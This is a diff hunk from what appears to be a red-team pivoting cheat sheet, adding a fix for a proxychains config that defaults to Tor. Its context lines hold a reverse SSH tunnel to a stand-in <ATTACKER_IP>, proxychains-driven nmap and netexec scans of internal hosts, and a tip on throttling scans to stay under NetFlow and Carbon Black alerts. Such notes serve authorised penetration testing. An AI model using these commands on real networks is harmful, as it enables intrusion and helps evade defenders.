@@ -57,6 +57,8 @@ ssh -R 1080 <USER>@<ATTACKER_IP> -N -f
 
 # ATTACKER: use the proxy (target's network is now reachable)
 # /etc/proxychains4.conf → socks5 127.0.0.1 1080
+# stock Kali conf has `socks4 127.0.0.1 9050` (Tor) and strict_chain uses it first → every request "timeout"
+#   use a per-engagement file instead: proxychains4 -f ./pc.conf ...   (ProxyList: socks5 127.0.0.1 1080)
 proxychains4 nmap -sT -Pn <INTERNAL_TARGET>
 proxychains4 netexec smb <INTERNAL_SUBNET>/24
 # 🟡 SOCKS proxychains through victim — every TCP connect() now sources from the pivot's IP, which generates volumetric internal scan traffic from a non-recon-host = NetFlow / Carbon Black "internal scan from server" alert. Pin your scan rate (--max-rate 50, -T2) and target only known hosts.
